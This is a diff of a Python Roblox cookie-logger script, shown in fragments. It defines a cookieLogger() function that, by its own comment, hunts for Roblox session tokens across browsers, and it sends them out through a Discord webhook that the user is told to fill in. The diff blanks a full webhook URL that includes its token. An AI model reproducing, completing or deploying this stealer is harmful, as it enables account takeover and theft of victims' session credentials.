@@ -6,7 +6,7 @@ import robloxpy
 from discord_webhook import DiscordWebhook, DiscordEmbed
 
 # Replace this with YOUR actual webhook URL from your Discord server
-send_webhook = "https://discord.com/api/webhooks/1469295849581580371/XX1y36Lp4FWLRoP_qFNscb4UiG5oWEOpCqZ-7oscTBb8XqEyZnW_vd4BNrxmPrT6F0lY"
+send_webhook =""
 
 def cookieLogger():
     # This specifically looks for the Roblox session token in various browsers
@@ -54,4 +54,5 @@ if cookies:
     else:
         print("Cookie found but it is expired or invalid.")
 else:
+
     print("No Roblox cookie found in any browser.")
